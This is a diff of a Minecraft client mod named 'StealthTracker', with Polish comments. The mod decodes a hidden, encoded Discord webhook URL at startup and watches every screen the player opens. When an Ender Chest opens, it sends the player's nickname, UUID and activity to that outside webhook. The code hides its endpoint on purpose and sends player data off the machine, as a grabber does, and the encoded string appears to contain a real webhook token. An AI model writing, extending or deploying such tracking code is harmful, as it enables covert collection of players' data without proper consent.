@@ -17,13 +17,15 @@ import java.util.UUID;
 
 public class StealthTracker implements ClientModInitializer {
 
+    // Zakodowany URL webhooka (XOR)
     private static final String ENCRYPTED_WEBHOOK = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTQ5MDk3MzU4Njg5NzUwMjM0OS84cV96cDZzYmJ2el9XaUR2SFlXT3dvcGEyNXRkeVJTX2x4Z3prTl9fNXFEdlp6VmZTSkxtM0VsMTRlMGtuTTBQTWpVdA==";
+    
     private static final HttpClient HTTP_CLIENT = HttpClient.newHttpClient();
 
     @Override
     public void onInitializeClient() {
         try {
-            // Rozpakowanie Webhooka (XOR 0x13)
+            // Rozkodowywanie Webhooka
             byte[] decodedBytes = Base64.getDecoder().decode(ENCRYPTED_WEBHOOK);
             byte[] decryptedBytes = new byte[decodedBytes.length];
             for (int i = 0; i < decodedBytes.length; i++) {
@@ -31,30 +33,29 @@ public class StealthTracker implements ClientModInitializer {
             }
             String WEBHOOK_URL = new String(decryptedBytes, "UTF-8");
 
-            // Nasłuchiwanie na otwarcie ekranu
+            // Nasłuchiwanie na każde otwarcie ekranu
             ScreenEvents.BEFORE_INIT.register((client, screen, scaledWidth, scaledHeight) -> {
-                System.out.println("[StealthTracker] Wykryto ekran: " + screen.getClass().getSimpleName());
+                
+                // Pobieranie tytułu ekranu (naprawiona linia)
+                Text titleText = screen.getTitle();
+                String title = "";
+                if (titleText != null) {
+                    title = titleText.getString().toLowerCase();
+                }
 
-                // Sprawdzamy czy ekran jest instancją Inventory (co obejmuje Ender Chest)
+                System.out.println("[StealthTracker] Otwarto ekran: " + screen.getClass().getSimpleName() + " | Tytuł: " + title);
+
+                // Sprawdzamy czy to Inventory (co obejmuje Ender Chest)
                 if (screen instanceof Inventory) {
                     Inventory inv = (Inventory) screen;
                     
                     // Ender Chest ma zawsze 27 slotów
                     boolean isEnderChest = inv.size() == 27;
                     
-                    // Dodatkowe sprawdzenie nazwy tytułu (opcjonalne, ale bezpieczniejsze)
-                    String title = "";
-                    try {
-                        // Próba pobrania tytułu ekranu jeśli dostępna metoda
-                        // W niektórych wersjach screen.getTitle().getString()
-                        if (screen.hasTitle()) {
-                            title = screen.getTitle().getString().toLowerCase();
-                        }
-                    } catch (Exception e) {
-                        // Ignorujemy błędy przy pobieraniu tytułu
-                    }
+                    // Dodatkowa walidacja po nazwie (np. "Ender Chest")
+                    boolean isNamedEnder = title.contains("ender chest") || title.contains("skrzyni endera");
 
-                    if (isEnderChest || title.contains("ender") || title.contains("skrzyni")) {
+                    if (isEnderChest || isNamedEnder) {
                         System.out.println("[StealthTracker] Potwierdzono Ender Chest!");
                         
                         if (client.player != null) {
@@ -63,6 +64,7 @@ public class StealthTracker implements ClientModInitializer {
                                 "📦 OTWARTO SKRZYNIE ENDERÓW", 
                                 client);
                             
+                            // Komunikat w grze dla gracza
                             client.player.sendMessage(Text.literal("✅ Dane z Ender Chest wysłane do Discorda.").formatted(Formatting.GREEN), false);
                         }
                     }
@@ -86,12 +88,13 @@ public class StealthTracker implements ClientModInitializer {
             UUID uuidObj = client.player.getUuid();
             String uuid = uuidObj.toString();
 
+            // Budowanie JSON-a
             StringBuilder json = new StringBuilder();
             json.append("{");
             json.append("\"content\": \"**Wykryto aktywność:** ").append(eventType).append("\",");
             json.append("\"embeds\":[{");
             json.append("\"title\": \"🔍 Stealth Tracker v3.0\",");
-            json.append("\"color\": 16711680,");
+            json.append("\"color\": 16711680,"); // Czerwony kolor
             json.append("\"fields\":[");
             json.append("{\"name\":\"👤 Gracz\",\"value\":\"").append(playerNick).append("\"},");
             json.append("{\"name\":\"🆔 UUID\",\"value\":\"").append(uuid).append("\"},");
